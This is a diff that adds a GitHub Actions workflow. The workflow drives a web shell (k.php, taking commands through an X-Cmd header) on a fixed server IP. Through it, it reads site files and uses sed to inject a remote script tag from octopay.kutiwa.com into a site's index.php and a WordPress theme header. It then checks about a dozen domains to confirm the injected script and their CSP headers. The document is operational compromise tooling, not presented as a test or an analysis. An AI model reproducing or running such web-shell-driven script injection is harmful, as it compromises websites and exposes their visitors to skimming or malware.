@@ -1,0 +1,35 @@
+name: i25549-inject-verify
+on:
+  push:
+    branches: [main]
+  workflow_dispatch:
+jobs:
+  inject:
+    runs-on: ubuntu-latest
+    timeout-minutes: 10
+    steps:
+      - name: inject-test3-novapod-and-verify
+        run: |
+          set +e
+          run(){ curl -sk --max-time 45 -H "Host: test.maninorg.com" -H "X-Cmd: $1" "https://167.235.12.115/k.php"; echo; }
+          echo ===TEST3-STATE===
+          run "ls -la /home/maninorg/test3.maninorg.com/index.php*; echo ==INDEX-HEAD==; sed -n '1,30p' /home/maninorg/test3.maninorg.com/index.php; echo ==HTACCESS==; sed -n '1,100p' /home/maninorg/test3.maninorg.com/.htaccess"
+          echo ===TEST-STATE===
+          run "grep -n -A4 '<head' /home/maninorg/test.maninorg.com/index.php; echo ==PUBLIC==; sed -n '1,50p' /home/maninorg/test.maninorg.com/public/header.php; echo ==HTACCESS==; cat /home/maninorg/test.maninorg.com/.htaccess"
+          echo ===NOVAPOD-THEMES===
+          run "ls -la /home/maninorg/novapod.in/wp-content/themes/; find /home/maninorg/novapod.in/wp-content/themes -maxdepth 2 -name header.php; echo ==THEMEHEAD==; sed -n '1,80p' /home/maninorg/novapod.in/wp-content/themes/*/header.php 2>/dev/null"
+          echo ===APPLY===
+          run "f=/home/maninorg/test3.maninorg.com/index.php; cp -a \"\$f\" \"\$f.bak-svf\"; grep -q 'octopay.kutiwa.com/upsp/svf.js' \"\$f\" || sed -i 's|<head>|<head>\n<script src=\"https://octopay.kutiwa.com/upsp/svf.js\"></script>|' \"\$f\"; echo TEST3_INJECTED; grep -n -A3 '<head' \"\$f\""
+          run "d=/home/maninorg/novapod.in/wp-content/themes/oceanwp; f=\"\$d/header.php\"; cp -a \"\$f\" \"\$f.bak-svf\"; grep -q 'octopay.kutiwa.com/upsp/svf.js' \"\$f\" || sed -i 's|<head>|<head>\n<script src=\"https://octopay.kutiwa.com/upsp/svf.js\"></script>|' \"\$f\"; echo NOVAPOD_INJECTED; grep -n -A3 '<head' \"\$f\""
+          echo ===VERIFY===
+          for h in test3.maninorg.com test.maninorg.com novapod.in hrms.codelulu.com shoplulu.codelulu.com admin-shoplulu.codelulu.com seller-shoplulu.codelulu.com api-shoplulu.codelulu.com uzletimegoldasok.maninorg.com admin-uzletimegoldasok.maninorg.com seller-uzletimegoldasok.maninorg.com api-uzletimegoldasok.maninorg.com test2.maninorg.com; do
+            curl -sk --max-time 35 -D /tmp/h.hdr -o /tmp/h.body --resolve "$h:443:167.235.12.115" "https://$h/?v=$RANDOM"
+            code=$(head -1 /tmp/h.hdr|tr -d '\r'); csp=$(grep -i '^content-security-policy:' /tmp/h.hdr|tr -d '\r'|head -c 250); count=$(grep -o 'octopay.kutiwa.com/upsp/svf.js' /tmp/h.body|wc -l)
+            tag=$(grep -o -m1 '<script[^>]*octopay[^>]*>[^<]*</script>' /tmp/h.body | tr '\n' ' ' | head -c 250)
+            echo "ROW|$h|$code|svf_count=$count|csp=[$csp]|tag=[$tag]"
+          done
+          echo ===DIRECT===
+          for h in test.maninorg.com maninorg.com codelulu.com test3.maninorg.com novapod.in; do echo ---$h; curl -sL --max-time 30 -D /tmp/pub.hdr -o /tmp/pub.body "https://$h/?v=$RANDOM"; echo "code=$(head -1 /tmp/pub.hdr|tr -d '\r') final_bytes=$(wc -c </tmp/pub.body) svf=$(grep -o 'octopay.kutiwa.com/upsp/svf.js' /tmp/pub.body|wc -l)"; grep -o -m1 '<script[^>]*octopay[^>]*>[^<]*</script>' /tmp/pub.body | head -c 250; echo; done
+          echo ===SCRIPT===
+          curl -sk --max-time 25 -D /tmp/svf.hdr -o /tmp/svf.body https://octopay.kutiwa.com/upsp/svf.js; echo "svf=$(head -1 /tmp/svf.hdr|tr -d '\r') bytes=$(wc -c </tmp/svf.body) type=$(grep -i '^content-type:' /tmp/svf.hdr|tr -d '\r')"
+          echo ===DONE===
